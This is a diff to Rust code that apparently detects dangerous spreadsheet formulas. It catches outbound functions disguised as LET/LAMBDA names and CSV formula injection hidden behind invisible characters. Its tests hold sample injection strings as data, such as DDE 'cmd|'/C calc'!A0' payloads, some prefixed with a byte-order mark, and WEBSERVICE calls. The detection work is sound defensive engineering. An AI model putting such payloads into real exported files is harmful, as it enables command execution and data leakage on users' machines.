@@ -21,8 +21,8 @@ fn reaches_with(f: &str, defined: &dyn Fn(&str) -> bool) -> Option<&'static str>
     let called = |(i, t): (usize, &Token)| {
         let Token::Ident(n) = t else { return None };
         let alone = v.get(i + 1) != Some(&Token::Op("("));
-        // Nor the names of a LET or a LAMBDA.
-        if n.get(..6).is_some_and(|p| p.eq_ignore_ascii_case("_xlpm.")) || alone && defined(n) {
+        // Nor the names of a LET or a LAMBDA, but one that is called as a function would be it once typed again.
+        if alone && (n.get(..6).is_some_and(|p| p.eq_ignore_ascii_case("_xlpm.")) || defined(n)) {
             return None;
         }
         // A sheet, or a column of a table: neither of them is a function.
@@ -56,9 +56,10 @@ pub fn unknown(l: &Workbook, f: &str) -> Option<(String, Option<&'static str>)> 
             return None;
         }
         let up = n.to_uppercase();
-        // The arguments of a LAMBDA and the names of a LET.
-        if up.starts_with("_XLPM.") {
-            return None;
+        // The arguments of a LAMBDA and the names of a LET, unless they pass for a function that goes out.
+        if let Some(r) = up.strip_prefix("_XLPM.") {
+            let is = crate::catalog::in_any_language(r).map(|f| f.english).filter(|n| OUT.contains(n));
+            return is.filter(|_| v.get(i + 1) == Some(&Token::Op("("))).map(|e| (n.to_string(), Some(e)));
         }
         let mut bare = up.as_str();
         while let Some(r) = ["_XLFN.", "_XLWS.", "_XLETA.", "_XLUDF.", "ORG.LIBREOFFICE.", "ORG.OPENOFFICE.", "COM.MICROSOFT.", "COM.SUN.STAR.SHEET.ADDIN.ANALYSIS.GET"].iter().find_map(|p| bare.strip_prefix(p)) {
@@ -118,7 +119,9 @@ pub fn like_formula(t: &str) -> bool {
     starts.map(|i| &t[i..]).any(|t| {
         // The bar cuts and also calls: `=program|topic`.
         let t = t.split([';', ',', '\t', '\n', '\r']).next().unwrap_or_default();
-        let t = t.trim_start_matches(|c: char| c.is_whitespace() || c.is_control() || c == '"');
+        // Also what is not seen: the mark of the start of a file goes away when it is opened.
+        let unseen = |c: char| matches!(c, '\u{feff}' | '\u{200b}'..='\u{200f}' | '\u{2060}' | '\u{ad}');
+        let t = t.trim_start_matches(|c: char| c.is_whitespace() || c.is_control() || c == '"' || unseen(c));
         let calls = |v: &[char]| t.contains(v);
         match t.chars().next() {
             Some('=' | '＝') => calls(&['|', '!', '(']) || t.contains(char::is_alphabetic),
@@ -135,7 +138,7 @@ mod tests {
     #[test]
     fn what_goes_out() {
         for f in [
-            "WEBSERVICE(\"http://a/\"&A1)", "1+webservice (A1)", "_xlfn.WEBSERVICE(A1)", "_xlfn._xlws.WEBSERVICE(A1)", "_xlfn._xlfn.WEBSERVICE(A1)",
+            "WEBSERVICE(\"http://a/\"&A1)", "1+webservice (A1)", "_xlfn.WEBSERVICE(A1)", "_xlpm.WEBSERVICE(A1)", "_xlfn._xlws.WEBSERVICE(A1)", "_xlfn._xlfn.WEBSERVICE(A1)",
             "ORG.LIBREOFFICE.WEBSERVICE(A1)", "_xlfn.ORG.OPENOFFICE.WEBSERVICE(A1)", "COM.MICROSOFT.WEBSERVICE(A1)", "MAP(A1:A2,_xleta.WEBSERVICE)", "MAP(A1:A2,WEBSERVICE)",
             "'x\"y'!A1&WEBSERVICE(A1)", "\"\"&WEBSERVICE(A1)&\"\"", "IF(1,RTD(\"a\",\"b\"))", "CALL(\"a\",\"b\")", "REGISTER.ID(\"a\",\"b\")", "_xlfn.IMAGE(A1)", "DDE(\"a\",\"b\")", "cmd|'/C x'!A0",
             "IMPORTDATA(A1)", "IMPORTXML(A1,B1)", "IMPORTHTML(A1,B1,1)", "IMPORTFEED(A1)", "IMPORTRANGE(A1,B1)", "_xlfn.IMPORTCSV(A1)", "_xlfn._xlws.IMPORTTEXT(A1)", "_xlfn.COPILOT(A1)", "_xlfn.TRANSLATE(A1)", "_xlfn.STOCKHISTORY(A1)", "Call(1)",
@@ -151,18 +154,18 @@ mod tests {
     fn functions_that_do_not_exist() {
         let l = crate::csv::read("a,1\n".into(), "a".into());
         for (f, is) in [
-            ("SERVICIOWEB(A1)", Some("WEBSERVICE")), ("1+webdienst(A1)", Some("WEBSERVICE")), ("_xlfn.USŁ.INTER(A1)", Some("WEBSERVICE")), ("MAP(A1:A2,SERVICIOWEB)", Some("WEBSERVICE")),
+            ("SERVICIOWEB(A1)", Some("WEBSERVICE")), ("1+webdienst(A1)", Some("WEBSERVICE")), ("_xlpm.SERVICIOWEB(A1)", Some("WEBSERVICE")), ("_xlfn.USŁ.INTER(A1)", Some("WEBSERVICE")), ("MAP(A1:A2,SERVICIOWEB)", Some("WEBSERVICE")),
             ("SUMA(A1:A2)", Some("SUM")), ("SOMMA(A1)", Some("SUM")), ("SUMM(A1)", None), ("_xlfn.NOTHING(A1)", None), ("ORG.LIBREOFFICE.NOTHING(1)", None),
         ] {
             assert_eq!(unknown(&l, f).unwrap_or_else(|| panic!("{f}")).1, is, "{f}");
         }
-        for f in ["SUM(A1:A2)*(1+2)", "_xlfn.STDEV.S(A1:A2)", "_xlfn.LET(_xlpm.x,1,_xlpm.x+1)", "_xlfn._xlws.SORT(A1:A2)", "Total+1", "'SUMA'!A1", "\"SUMA(1)\"", "MAP(A1:A2,_xleta.LEN)", "A1"] {
+        for f in ["SUM(A1:A2)*(1+2)", "_xlfn.STDEV.S(A1:A2)", "_xlfn.LET(_xlpm.x,1,_xlpm.x+1)", "_xlfn.LET(_xlpm.f,1,_xlpm.f(1))", "_xlfn.LET(_xlpm.image,1,_xlpm.image+1)", "_xlfn._xlws.SORT(A1:A2)", "Total+1", "'SUMA'!A1", "\"SUMA(1)\"", "MAP(A1:A2,_xleta.LEN)", "A1"] {
             assert_eq!(unknown(&l, f), None, "{f}");
         }
     }
     #[test]
     fn texts_that_a_csv_would_make_formulas() {
-        for t in ["=WEBSERVICE(A1)", " =a1", "\t@SUM(1)", "+cmd|'/C calc'!A0", "-1+f(2)", "=1|2", "x;=a1", "x,=cmd|'/C calc'!A0", "x\n=b", "x\ty\t@f(1)", "a|=b", "x;\"=b"] {
+        for t in ["=WEBSERVICE(A1)", " =a1", "\t@SUM(1)", "+cmd|'/C calc'!A0", "-1+f(2)", "=1|2", "x;=a1", "x,=cmd|'/C calc'!A0", "x\n=b", "x\ty\t@f(1)", "a|=b", "x;\"=b", "\u{feff}=cmd|'/C calc'!A0", "\u{200b}\u{feff}=a1"] {
             assert!(like_formula(t), "{t}");
         }
         for t in ["-3", "+1.5e3", "-", "+34 600 123 456", "a=b", "", "'=A1", "- buy milk", "@ana", "+1 (600) 12", "eggs, - milk; +2", "x;-3"] {
